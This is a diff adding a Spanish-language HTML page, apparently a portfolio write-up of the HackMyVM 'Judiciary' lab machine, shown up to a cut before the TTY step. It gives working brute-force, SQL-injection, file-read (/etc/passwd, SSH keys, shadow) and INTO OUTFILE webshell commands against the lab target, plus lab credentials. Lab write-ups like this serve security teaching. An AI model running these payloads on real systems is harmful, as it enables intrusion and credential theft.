+<!-- ░░ FONDO ░░ -->
+<div class="bg" aria-hidden="true">
+  <div class="bg-wash"></div>
+  <svg class="bg-paths" viewBox="0 0 1440 900" preserveAspectRatio="xMidYMid slice">
+    <path d="M-80,160 C260,60 520,300 820,210 1120,120 1300,330 1520,250" style="animation-delay:0s"/>
+    <path d="M-80,300 C300,210 560,450 880,350 1180,258 1340,470 1520,390" style="animation-delay:2.1s"/>
+    <path d="M-80,440 C240,350 540,590 860,490 1160,395 1360,610 1520,530" style="animation-delay:4.3s"/>
+    <path d="M-80,580 C280,490 580,730 900,630 1200,535 1380,750 1520,670" style="animation-delay:6.4s"/>
+    <path d="M-80,720 C260,630 520,870 840,770 1140,675 1340,890 1520,810" style="animation-delay:8.6s"/>
+    <path d="M-80,60 C320,-40 600,200 920,100 1220,8 1400,220 1520,140" style="animation-delay:10.8s"/>
+    <path d="M-80,860 C300,770 560,1010 880,910 1180,818 1360,1030 1520,950" style="animation-delay:12.9s"/>
+  </svg>
+  <div class="bg-dots"></div>
+  <div class="bg-grain"></div>
+</div>
+
+<!-- ░░ ÍNDICE LATERAL ░░ -->
+<nav class="docknav" id="docknav" aria-label="Índice del expediente">
+  <a href="#portada"><span>Carátula</span><i></i></a>
+  <a href="#recon"><span>Reconocimiento</span><i></i></a>
+  <a href="#web"><span>Enumeración web</span><i></i></a>
+  <a href="#acceso"><span>Acceso</span><i></i></a>
+  <a href="#sqli"><span>Inyección SQL</span><i></i></a>
+  <a href="#rce"><span>Ejecución remota</span><i></i></a>
+  <a href="#suid"><span>SUID tree</span><i></i></a>
+  <a href="#crack"><span>Yescrypt</span><i></i></a>
+  <a href="#root"><span>Root</span><i></i></a>
+  <a href="#flags"><span>Flags</span><i></i></a>
+  <a href="#remediacion"><span>Remediación</span><i></i></a>
+  <a href="#lecciones"><span>Lecciones</span><i></i></a>
+</nav>
+
+<div class="wrap">
+<nav class="portfolio-nav" aria-label="Navegación del portfolio"><a href="https://github.com/W4lterSec/cybersecurity-labs/tree/main/red-team">← Red Team</a><span>💻 W4lterSec · Judiciary</span><a href="#flags">Ver flags</a></nav>
+
+<!-- ════════════════ PORTADA ════════════════ -->
+<header class="cover shell" id="portada">
+  <div class="caratula" id="caratula">
+
+    <div class="seal" aria-hidden="true">
+      <svg viewBox="0 0 120 120">
+        <g class="ring" style="transform-origin:60px 60px">
+          <circle cx="60" cy="60" r="55" fill="none" stroke="currentColor" stroke-width="1" stroke-dasharray="3 5"/>
+        </g>
+        <circle cx="60" cy="60" r="47" fill="none" stroke="currentColor" stroke-width="3"/>
+        <circle cx="60" cy="60" r="41" fill="none" stroke="currentColor" stroke-width="1"/>
+        <path d="M60 30 L60 74 M44 38 L76 38 M38 50 L50 50 M70 50 L82 50
+                 M38 50 L44 66 L32 66 Z M82 50 L88 66 L76 66 Z M48 78 L72 78"
+              fill="none" stroke="currentColor" stroke-width="2.4" stroke-linejoin="round"/>
+        <text x="60" y="97" text-anchor="middle" font-family="IBM Plex Mono,monospace"
+              font-size="11" font-weight="600" letter-spacing="1.6" fill="currentColor">ROOTED</text>
+      </svg>
+    </div>
+
+    <p class="tribunal"><span>Tribunal de Distrito de HackMyVM</span><span class="sep">&nbsp;·&nbsp;</span><span>Sala de Pruebas Digitales</span></p>
+
+    <div class="caption">
+      <h1 class="party" data-reveal>El Pentester</h1>
+      <p class="versus">contra</p>
+      <p class="party b" data-reveal>Judiciary</p>
+    </div>
+
+    <dl class="docket">
+      <div><dt>Expediente</dt><dd>192.168.1.34</dd></div>
+      <div><dt>Hostname</dt><dd>judiciary.hmv</dd></div>
+      <div><dt>Jurisdicción</dt><dd>Ubuntu · Apache 2.4.66</dd></div>
+      <div><dt>Vista</dt><dd>29 nov 2026</dd></div>
+      <div><dt>Fallo</dt><dd class="ok">uid=0(root)</dd></div>
+    </dl>
+
+    <div class="term" role="img" aria-label="Terminal mostrando el escaneo nmap inicial: puertos 22 SSH y 80 HTTP abiertos.">
+      <div class="term-bar"><b></b><b></b><b></b> acta de reconocimiento <span>eth0 · 192.168.1.0/24</span></div>
+      <div class="term-body" id="termBody"></div>
+    </div>
+
+    <div class="cta-row">
+      <a class="btn solid" href="#recon">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 5v14M5 12l7 7 7-7"/></svg>
+        Abrir el expediente
+      </a>
+      <a class="btn" href="#flags">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 21V4h9l-1 3 1 3H4"/><path d="M13 4h7l-2 3 2 3h-7"/></svg>
+        Ir a las flags
+      </a>
+    </div>
+  </div>
+</header>
+
+<!-- ════════════════ SUMARIO + CONTADORES ════════════════ -->
+<section class="shell" id="sumario">
+  <div class="minuta">
+    <span class="folio">SUMARIO</span>
+    <h2>Lo que ocurrió, <em>en diez movimientos</em></h2>
+  </div>
+
+  <p class="lede">
+    Judiciary simula el portal interno de un tribunal: un sistema de <em>e-filing</em> donde los
+    abogados se autentican con su número de colegiado en lugar de un usuario. Esa decisión de
+    diseño es el primer eslabón de la cadena, porque el identificador de login aparece publicado
+    en una página informativa. A partir de ahí, cada capa cede por una razón distinta.
+  </p>
+
+  <div class="tally" id="tally">
+    <div><b data-to="65535" data-sep=".">0</b><small>puertos escaneados</small></div>
+    <div><b data-to="2">0</b><small>puertos abiertos</small></div>
+    <div><b class="gold" data-to="3051234" data-sep=".">0</b><small>contraseñas probadas</small></div>
+    <div><b class="red" data-to="4">0</b><small>hallazgos críticos</small></div>
+    <div><b data-to="6" data-suf="s">0</b><small>crack de yescrypt</small></div>
+  </div>
+
+  <div class="chain" id="chain" style="margin-top:3rem">
+    <div class="chain-fill" id="chainFill"></div>
+
+    <article class="link"><span class="pin">01</span>
+      <h3>Reconocimiento</h3>
+      <p>Solo SSH y HTTP abiertos. Sin credenciales, el vector tiene que ser la web; SSH queda anotado para más tarde.</p></article>
+
+    <article class="link"><span class="pin">02</span>
+      <h3>Enumeración web</h3>
+      <p><code>/uploads/</code> con listado abierto y lleno de señuelos. El único fichero útil, un <code>.bak</code>, no por su payload sino por lo que revela: el formato del usuario y que ese directorio ejecuta PHP.</p></article>
+
+    <article class="link"><span class="pin">03</span>
+      <h3>Usuario válido filtrado</h3>
+      <p><code>case-info.php</code> publica los letrados de cada caso con su colegiado incluido: <code>BAR-1337-NL</code>.</p></article>
+
+    <article class="link"><span class="pin">04</span>
+      <h3>Fuerza bruta del login</h3>
+      <p>Sin rate-limit, sin lockout, sin CAPTCHA. Las listas temáticas fallan; rockyou completo acierta en <code>thebestlawyer</code>.</p></article>
+
+    <article class="link"><span class="pin">05</span>
+      <h3>Inyección SQL apilada</h3>
+      <p>El buscador del dashboard concatena el parámetro y lo ejecuta con <code>multi_query()</code>. Eso no es una SQLi de lectura: es una de escritura.</p></article>
+
+    <article class="link"><span class="pin">06</span>
+      <h3>Lectura del filesystem</h3>
+      <p><code>secure_file_priv</code> vacío y privilegio <code>FILE</code> en la cuenta de la aplicación. <code>LOAD_FILE()</code> entrega el código fuente y los usuarios del sistema.</p></article>
+
+    <article class="link"><span class="pin">07</span>
+      <h3>Ejecución remota</h3>
+      <p>El webroot no es escribible, pero <code>uploads/</code> sí. <code>INTO OUTFILE</code> planta una webshell y aparece <code>www-data</code>.</p></article>
+
+    <article class="link"><span class="pin">08</span>
+      <h3>SUID anómalo</h3>
+      <p><code>/usr/bin/tree</code> con bit SUID. No da shell, pero <code>--fromfile</code> lee cualquier fichero como root: la flag de usuario y <code>/etc/shadow</code>.</p></article>
+
+    <article class="link"><span class="pin">09</span>
+      <h3>Crack de yescrypt</h3>
+      <p>Ni john ni hashcat reconocen el formato <code>$y$</code>. La verificación se delega en <code>libcrypt.so.1</code> vía <code>ctypes</code>: <code>justice</code> en seis segundos.</p></article>
+
+    <article class="link"><span class="pin">10</span>
+      <h3>Root</h3>
+      <p><code>suedoe</code> pertenece al grupo <code>sudo</code>. SSH, <code>sudo su</code>, y el expediente queda cerrado.</p></article>
+  </div>
+</section>
+
+<!-- ════════════════ 1. RECONOCIMIENTO ════════════════ -->
+<section class="shell" id="recon">
+  <div class="minuta">
+    <span class="folio">FOLIO 01</span>
+    <h2>Reconocimiento: <em>dos puertos y nada más</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA A</span>
+      <h3>Superficie de ataque</h3>
+      <span class="tag">nmap · whatweb</span>
+    </div>
+    <p>Primera pasada sobre los 65 535 puertos TCP para no dejar nada atrás, y después fingerprinting dirigido sobre lo que responda.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="c"># descubrimiento en el segmento</span>
+sudo arp-scan --interface=eth0 --localnet
+<span class="o">192.168.1.34  08:00:27:xx:xx:xx  PCS Systemtechnik GmbH (VirtualBox)</span>
+
+<span class="c"># variables para toda la sesión</span>
+<span class="k">export</span> IP=192.168.1.34 URL=http://192.168.1.34
+
+<span class="c"># todos los puertos, rápido</span>
+nmap -p- --min-rate 5000 -Pn -n -vvv -oG nmap/allports <span class="s">$IP</span>
+<span class="c"># fingerprinting dirigido</span>
+nmap -p22,80 -sC -sV -Pn -n -oN nmap/targeted <span class="s">$IP</span></pre>
+    </div>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>salida<button class="copy" type="button">copiar</button></div>
+<pre><span class="o">PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH (Ubuntu)
+80/tcp open  http    Apache httpd 2.4.66 ((Ubuntu))
+|_http-title: Judiciary e-Filing Portal</span></pre>
+    </div>
+
+    <div class="note">
+      Ninguna versión es vulnerable: Apache 2.4.66 está al día y OpenSSH no ofrece nada remoto.
+      <strong>El vector tiene que ser la aplicación web.</strong> SSH se anota para después —
+      si aparecen credenciales de sistema, ahí está la puerta a una shell estable.
+    </div>
+
+    <h4>Resolución de nombre</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">echo</span> <span class="s">"192.168.1.34 judiciary.hmv"</span> | sudo tee -a /etc/hosts</pre>
+    </div>
+
+    <h4>Stack identificado</h4>
+    <p>LAMP clásico: Apache + PHP + MySQL/MariaDB. Esto orienta toda la fase siguiente hacia SQLi, inclusión de ficheros y subida de archivos.</p>
+  </article>
+</section>
+
+<!-- ════════════════ 2. ENUMERACIÓN WEB ════════════════ -->
+<section class="shell" id="web">
+  <div class="minuta">
+    <span class="folio">FOLIO 02</span>
+    <h2>Enumeración web: <em>el valor está en los metadatos</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA B</span>
+      <h3>Mapa de la aplicación</h3>
+      <span class="tag">feroxbuster</span>
+    </div>
+
+    <div class="tbl-scroll">
+      <table>
+        <caption>Rutas descubiertas</caption>
+        <thead><tr><th scope="col">Ruta</th><th scope="col">Código</th><th scope="col">Función</th></tr></thead>
+        <tbody>
+          <tr><td><code>/index.php</code></td><td>200</td><td>Landing del tribunal, avisos y enlaces</td></tr>
+          <tr><td><code>/login.php</code></td><td>200</td><td>Acceso de letrados mediante <strong>BAR-ID</strong> + contraseña</td></tr>
+          <tr><td><code>/case-info.php</code></td><td>200</td><td>Consulta pública de información de casos</td></tr>
+          <tr><td><code>/dashboard.php</code></td><td>302</td><td>Panel privado — redirige al login sin sesión</td></tr>
+          <tr><td><code>/uploads/</code></td><td>200</td><td>Directorio con <strong>listado activado</strong></td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <p>El detalle que cambia la estrategia: el login <strong>no pide usuario ni email, pide un número de colegiado</strong> con formato propio. <code>admin</code> o <code>administrator</code> no sirven de nada. Hay que descubrir el formato y un valor válido.</p>
+
+    <h4>Los señuelos de <code>/uploads/</code></h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>/uploads/<button class="copy" type="button">copiar</button></div>
+<pre><span class="o">botnet_cnc_config.json
+onion_address.txt
+dump.pcap
+phishing_template.html
+steganography_image.png
+strategy.docx</span>
+<span class="w">nullsec_exploit.py.bak</span>   <span class="c">← el único con valor real</span></pre>
+    </div>
+
+    <div class="note danger">
+      <strong>Rabbit hole.</strong> Ninguno de esos ficheros conduce al foothold: el <code>.pcap</code> no tiene
+      credenciales, la imagen no esconde nada útil y el <code>.onion</code> no resuelve. Es decoración
+      para quemar horas.
+    </div>
+
+    <p>Pero el <code>.bak</code> sí aporta. Simula a un atacante anterior subiendo un <code>.phtml</code> por el formulario de <em>e-filing</em>, y con ello confirma dos cosas:</p>
+
+    <div class="tbl-scroll">
+      <table>
+        <caption>Lo que revela nullsec_exploit.py.bak</caption>
+        <thead><tr><th scope="col">Dato</th><th scope="col">Por qué importa</th><th scope="col">Se usa en</th></tr></thead>
+        <tbody>
+          <tr><td>Formato de usuario <code>BAR-&lt;XXXX&gt;-NL</code></td><td>Define qué buscar en las páginas públicas</td><td>Folio 03</td></tr>
+          <tr><td><code>/uploads/</code> ejecuta PHP</td><td>Destino escribible donde plantar código</td><td>Folio 05</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <div class="note">
+      En una máquina llena de señuelos, el valor de un fichero rara vez es su payload:
+      <strong>es el metadato que revela</strong> — formatos de identificador, rutas escribibles,
+      nombres de usuario, versiones.
+    </div>
+  </article>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA C</span>
+      <h3>El colegiado publicado</h3>
+      <span class="tag">case-info.php</span>
+    </div>
+    <p>La página pública de consulta lista los letrados asignados a cada expediente, con su número de colegiado incluido.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>curl -s <span class="s">$URL</span>/case-info.php | sed <span class="s">'s/&lt;[^&gt;]*&gt;//g'</span> | grep -Ei <span class="s">'bar-|counsel'</span>
+
+<span class="g">Ali Bee — Counsel — BAR-1337-NL</span></pre>
+    </div>
+
+    <div class="cred">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M15 7a4 4 0 100 8 4 4 0 000-8z"/><path d="M11 11H3M3 8v6"/></svg>
+      <span class="ky">USUARIO VÁLIDO</span>
+      <span class="vl">BAR-1337-NL</span>
+    </div>
+
+    <h4>Antes de forzar: ¿es inyectable el login?</h4>
+    <p>Lo correcto es descartarlo primero. No lo es, y el código fuente (que leeremos en el folio 04) explica por qué.</p>
+
+    <div class="code">
+      <div class="code-top php"><span class="dot"></span>login.php<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">$stmt</span> = <span class="k">$conn</span>-&gt;prepare(<span class="s">"SELECT id, bar_id, password FROM staff WHERE bar_id = ?"</span>);
+<span class="k">$stmt</span>-&gt;bind_param(<span class="s">"s"</span>, <span class="k">$_POST</span>[<span class="s">'username'</span>]);
+<span class="k">$stmt</span>-&gt;execute();
+<span class="c">// ...</span>
+<span class="k">if</span> (hash(<span class="s">'sha256'</span>, <span class="k">$_POST</span>[<span class="s">'password'</span>]) === <span class="k">$row</span>[<span class="s">'password'</span>]) { <span class="c">/* OK */</span> }</pre>
+    </div>
+
+    <p><strong>Prepared statements</strong> y contraseñas en SHA-256. El login está bien construido: no hay bypass. Toca adivinar la contraseña.</p>
+  </article>
+</section>
+
+<!-- ════════════════ 3. ACCESO ════════════════ -->
+<section class="shell" id="acceso">
+  <div class="minuta">
+    <span class="folio">FOLIO 03</span>
+    <h2>Fuerza bruta: <em>rockyou hasta el final</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA D</span>
+      <h3>Un discriminante limpio</h3>
+      <span class="tag">ffuf</span>
+    </div>
+
+    <div class="tbl-scroll">
+      <table>
+        <caption>Respuesta del login</caption>
+        <thead><tr><th scope="col">Resultado</th><th scope="col">Estado</th><th scope="col">Señal</th></tr></thead>
+        <tbody>
+          <tr><td>Fallo</td><td><code>200 OK</code></td><td>Cuerpo con <code>Invalid BAR-ID or password</code></td></tr>
+          <tr><td>Éxito</td><td><code>302 Found</code></td><td><code>Location: dashboard.php</code></td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <p>Con eso, <code>-fr "Invalid BAR-ID"</code> filtra perfectamente. Y lo decisivo: <strong>no hay rate-limit, ni lockout, ni CAPTCHA, ni token CSRF</strong>. Barra libre.</p>
+
+    <h4>Intento 1 — listas temáticas (fallido)</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="c"># diccionario generado de la propia web + mutaciones</span>
+cewl -d 2 -m 5 -w loot/cewl.txt <span class="s">$URL</span>
+hashcat --stdout loot/cewl.txt -r /usr/share/hashcat/rules/best64.rule &gt; loot/cewl-mut.txt
+
+ffuf -u <span class="s">$URL</span>/login.php -X POST \
+  -H <span class="s">"Content-Type: application/x-www-form-urlencoded"</span> \
+  -d <span class="s">"username=BAR-1337-NL&amp;password=FUZZ"</span> \
+  -w loot/cewl-mut.txt -fr <span class="s">"Invalid BAR-ID"</span> -t 40
+
+<span class="o"># sin resultados — tampoco justice, court, lawyer...</span></pre>
+    </div>
+
+    <h4>Intento 2 — rockyou completo (acierto)</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>ffuf -u http://192.168.1.34/login.php -X POST \
+  -H <span class="s">"Content-Type: application/x-www-form-urlencoded"</span> \
+  -d <span class="s">"username=BAR-1337-NL&amp;password=FUZZ"</span> \
+  -w /usr/share/wordlists/rockyou.txt \
+  -fr <span class="s">"Invalid BAR-ID"</span> -t 40
+
+<span class="o">:: Progress: [3051234/14344392] :: 980 req/sec</span>
+<span class="g">thebestlawyer          [Status: 302, Size: 0, Words: 1, Lines: 1]</span></pre>
+    </div>
+
+    <div class="cred">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M7 11V7a5 5 0 0110 0v4"/><rect x="5" y="11" width="14" height="10" rx="2"/></svg>
+      <span class="ky">CREDENCIALES WEB</span>
+      <span class="vl">BAR-1337-NL : thebestlawyer</span>
+    </div>
+
+    <div class="note win">
+      Tres millones de líneas de profundidad en rockyou. <strong>Cuando lo temático falla, no descartes
+      la lista entera:</strong> sin rate-limit, el coste de probarla completa es solo tiempo.
+    </div>
+
+    <h4>Capturar la sesión</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>curl -s -c cj -X POST <span class="s">$URL</span>/login.php \
+  -d <span class="s">"username=BAR-1337-NL&amp;password=thebestlawyer"</span> -o /dev/null
+
+<span class="c"># el cookie jar 'cj' se reutiliza con -b cj en todo lo que sigue</span></pre>
+    </div>
+  </article>
+</section>
+
+<!-- ════════════════ 4. SQLi ════════════════ -->
+<section class="shell" id="sqli">
+  <div class="minuta">
+    <span class="folio">FOLIO 04</span>
+    <h2>Inyección SQL: <em>de leer a escribir</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA E</span>
+      <h3>Detección en el buscador del dashboard</h3>
+      <span class="tag">dashboard.php?search=</span>
+    </div>
+
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>bash + sql<button class="copy" type="button">copiar</button></div>
+<pre><span class="c"># 1. romper la consulta</span>
+curl -s -b cj <span class="s">"$URL/dashboard.php?search=x'"</span>
+<span class="w">→ error de sintaxis SQL: el parámetro se concatena sin sanear</span>
+
+<span class="c"># 2. repararla con UNION y sacar metadatos</span>
+curl -s -b cj --get <span class="s">"$URL/dashboard.php"</span> --data-urlencode \
+  <span class="s">"search=x' UNION SELECT user(),database(),@@version-- -"</span>
+
+<span class="g">court_web@localhost | judiciary_db | 8.0.x</span></pre>
+    </div>
+
+    <div class="note">
+      El <code>UNION</code> de tres columnas funciona a la primera, así que la consulta original
+      selecciona tres campos. Si no lo supieras, se enumera con <code>ORDER BY n</code> incremental
+      hasta que falle: <code>ORDER BY 3</code> → OK, <code>ORDER BY 4</code> →
+      <em>Unknown column '4' in 'order clause'</em>.
+    </div>
+
+    <h4>Enumeración de la base de datos</h4>
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>sql<button class="copy" type="button">copiar</button></div>
+<pre><span class="c">-- tablas</span>
+x' <span class="k">UNION SELECT</span> table_name,2,3 <span class="k">FROM</span> information_schema.tables
+   <span class="k">WHERE</span> table_schema=<span class="s">'judiciary_db'</span>-- -
+
+<span class="c">-- columnas de staff</span>
+x' <span class="k">UNION SELECT</span> column_name,2,3 <span class="k">FROM</span> information_schema.columns
+   <span class="k">WHERE</span> table_name=<span class="s">'staff'</span>-- -
+
+<span class="c">-- hashes</span>
+x' <span class="k">UNION SELECT</span> bar_id,password,3 <span class="k">FROM</span> staff-- -</pre>
+    </div>
+
+    <p>Los hashes de <code>staff</code> son SHA-256 sin sal, y el de Ali Bee ya lo tenemos resuelto. Vía muerta: la base de datos <strong>no guarda credenciales de sistema</strong>. Hay que ir más allá de leer datos.</p>
+  </article>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA F</span>
+      <h3>El hallazgo real: <code>multi_query()</code></h3>
+      <span class="tag">stacked queries</span>
+    </div>
+
+    <p>La clave no es el <code>UNION</code>, es <strong>cómo ejecuta PHP la consulta</strong>:</p>
+
+    <div class="code">
+      <div class="code-top php"><span class="dot"></span>dashboard.php<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">$search</span> = <span class="k">$_GET</span>[<span class="s">'search'</span>] ?? <span class="s">''</span>;
+<span class="k">$sql</span> = <span class="s">"SELECT case_no, filed_by, doc_hash FROM ingestion_log
+        WHERE case_no LIKE '%<span class="k">$search</span>%'"</span>;
+<span class="k">$conn</span>-&gt;multi_query(<span class="k">$sql</span>);        <span class="w">// ← multi_query, no query()</span></pre>
+    </div>
+
+    <div class="tbl-scroll">
+      <table>
+        <caption>La diferencia que lo cambia todo</caption>
+        <thead><tr><th scope="col">Método</th><th scope="col">Sentencias</th><th scope="col">Qué habilita</th></tr></thead>
+        <tbody>
+          <tr><td><code>mysqli::query()</code></td><td>Una</td><td>SQLi de lectura (<code>UNION</code>)</td></tr>
+          <tr><td><code>mysqli::multi_query()</code></td><td>Varias, separadas por <code>;</code></td><td><strong>SQLi de escritura → RCE</strong></td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <p>Con el parámetro concatenado podemos cerrar la comilla, cerrar la sentencia y añadir SQL arbitrario:</p>
+
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>payload<button class="copy" type="button">copiar</button></div>
+<pre>search=x'; &lt;SENTENCIA ARBITRARIA&gt;-- -</pre>
+    </div>
+  </article>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA G</span>
+      <h3>Lectura del filesystem con <code>LOAD_FILE()</code></h3>
+      <span class="tag">secure_file_priv · FILE</span>
+    </div>
+
+    <p>Para leer y escribir ficheros desde MySQL hacen falta dos condiciones. Las dos se cumplen.</p>
+
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>sql<button class="copy" type="button">copiar</button></div>
+<pre>x' <span class="k">UNION SELECT</span> @@secure_file_priv,2,3-- -
+<span class="w">→ (cadena vacía)</span>
+
+x' <span class="k">UNION SELECT</span> grantee,privilege_type,3
+   <span class="k">FROM</span> information_schema.user_privileges
+   <span class="k">WHERE</span> grantee <span class="k">LIKE</span> <span class="s">"%court_web%"</span>-- -
+<span class="g">→ 'court_web'@'localhost' | FILE</span></pre>
+    </div>
+
+    <div class="tbl-scroll">
+      <table>
+        <caption>Valores de secure_file_priv</caption>
+        <thead><tr><th scope="col">Valor</th><th scope="col">Efecto</th></tr></thead>
+        <tbody>
+          <tr><td><code>NULL</code></td><td>Import/export de ficheros deshabilitado</td></tr>
+          <tr><td><code>/ruta/concreta/</code></td><td>Solo dentro de ese directorio</td></tr>
+          <tr><td><code>''</code> (vacío)</td><td><strong>Sin restricción: todo el filesystem</strong> ← nuestro caso</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <h4>Usuarios del sistema</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>curl -s -b cj --get <span class="s">"$URL/dashboard.php"</span> --data-urlencode \
+  <span class="s">"search=x' UNION SELECT LOAD_FILE('/etc/passwd'),2,3-- -"</span>
+
+<span class="o">root:x:0:0:root:/root:/bin/bash
+...</span>
+<span class="g">suedoe:x:1000:1000:Sue Doe:/home/suedoe:/bin/bash
+mlaw:x:1001:1001:M Law:/home/mlaw:/bin/bash
+jcase:x:1002:1002:J Case:/home/jcase:/bin/bash
+jmental:x:1003:1003:J Mental:/home/jmental:/bin/bash</span></pre>
+    </div>
+
+    <h4>Código fuente y credenciales de la aplicación</h4>
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre><span class="k">for</span> f <span class="k">in</span> index.php login.php dashboard.php config.php includes/config.php; <span class="k">do</span>
+  <span class="k">echo</span> <span class="s">"=== $f ==="</span>
+  curl -s -b cj --get <span class="s">"$URL/dashboard.php"</span> --data-urlencode \
+    <span class="s">"search=x' UNION SELECT LOAD_FILE('/var/www/html/$f'),2,3-- -"</span>
+<span class="k">done</span></pre>
+    </div>
+
+    <div class="code">
+      <div class="code-top php"><span class="dot"></span>config.php<button class="copy" type="button">copiar</button></div>
+<pre>define(<span class="s">'DB_HOST'</span>, <span class="s">'localhost'</span>);
+define(<span class="s">'DB_USER'</span>, <span class="s">'court_web'</span>);
+define(<span class="s">'DB_PASS'</span>, <span class="s">'CourtDBPassword2026!'</span>);
+define(<span class="s">'DB_NAME'</span>, <span class="s">'judiciary_db'</span>);</pre>
+    </div>
+
+    <div class="cred">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><ellipse cx="12" cy="6" rx="8" ry="3"/><path d="M4 6v12c0 1.7 3.6 3 8 3s8-1.3 8-3V6"/><path d="M4 12c0 1.7 3.6 3 8 3s8-1.3 8-3"/></svg>
+      <span class="ky">CREDENCIALES BD</span>
+      <span class="vl">court_web : CourtDBPassword2026!</span>
+    </div>
+
+    <div class="note">
+      Probadas por SSH contra los cuatro usuarios del sistema: <strong>no están reutilizadas</strong>.
+      Merecía el intento — la reutilización de contraseñas sigue siendo el atajo más rentable
+      del pentesting.
+    </div>
+
+    <h4>Ficheros que merece la pena leer siempre</h4>
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>sql<button class="copy" type="button">copiar</button></div>
+<pre>LOAD_FILE(<span class="s">'/etc/passwd'</span>)                     <span class="c">-- usuarios</span>
+LOAD_FILE(<span class="s">'/etc/shadow'</span>)                     <span class="c">-- NULL: mysql no puede leerlo</span>
+LOAD_FILE(<span class="s">'/etc/crontab'</span>)                    <span class="c">-- tareas programadas</span>
+LOAD_FILE(<span class="s">'/etc/apache2/sites-enabled/000-default.conf'</span>)
+LOAD_FILE(<span class="s">'/proc/self/environ'</span>)              <span class="c">-- entorno</span>
+LOAD_FILE(<span class="s">'/home/suedoe/.ssh/id_rsa'</span>)        <span class="c">-- claves privadas</span>
+LOAD_FILE(<span class="s">'/var/log/apache2/access.log'</span>)     <span class="c">-- log poisoning</span></pre>
+    </div>
+
+    <p><code>/etc/shadow</code> devuelve <code>NULL</code>: el usuario <code>mysql</code> no tiene permiso de lectura. Ese fichero caerá en el folio 06, por otra vía.</p>
+  </article>
+</section>
+
+<!-- ════════════════ 5. RCE ════════════════ -->
+<section class="shell" id="rce">
+  <div class="minuta">
+    <span class="folio">FOLIO 05</span>
+    <h2>Ejecución remota: <em>el subdirectorio que sí era escribible</em></h2>
+  </div>
+
+  <article class="phase" data-spot>
+    <div class="phase-head">
+      <span class="ex">PRUEBA H</span>
+      <h3>Webshell con <code>INTO OUTFILE</code></h3>
+      <span class="tag">www-data</span>
+    </div>
+
+    <h4>El intento obvio falla</h4>
+    <div class="code">
+      <div class="code-top sql"><span class="dot"></span>payload<button class="copy" type="button">copiar</button></div>
+<pre>search=x'; <span class="k">SELECT</span> <span class="s">'&lt;?php system($_GET["c"]); ?&gt;'</span>
+           <span class="k">INTO OUTFILE</span> <span class="s">'/var/www/html/shell.php'</span>-- -
+
+<span class="w">Can't create/write to file '/var/www/html/shell.php'
+(Errcode: 13 - Permission denied)</span></pre>
+    </div>
+
+    <p>El usuario <code>mysql</code> no puede escribir en el webroot. <strong>Pero</strong> — y aquí entra el dato guardado en el folio 02 — <code>/var/www/html/uploads/</code> sí es escribible, porque es el destino de las subidas del portal, <strong>y Apache interpreta PHP ahí</strong>.</p>
+
+    <div class="code">
+      <div class="code-top"><span class="dot"></span>bash<button class="copy" type="button">copiar</button></div>
+<pre>curl -s -b cj --get <span class="s">"$URL/dashboard.php"</span> --data-urlencode \
+<span class="s">"search=x'; SELECT '&lt;?php system(\$_GET[\"c\"]); ?&gt;'
+ INTO OUTFILE '/var/www/html/uploads/rapt0r.php'-- -"</span>
+
+curl -s <span class="s">"$URL/uploads/rapt0r.php?c=id"</span>
+<span class="g">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></pre>
+    </div>
+
+    <div class="note win">
+      <strong>Foothold conseguido:</strong> ejecución de comandos como <code>www-data</code>.
+    </div>
+
+    <div class="note danger">
+      <code>INTO OUTFILE</code> <strong>falla si el fichero ya existe</strong>, por diseño, para no
+      sobreescribir. Si repites el payload, cambia el nombre del fichero.
+    </div>
+
+    <h4>Shell interactiva y TTY</h4>
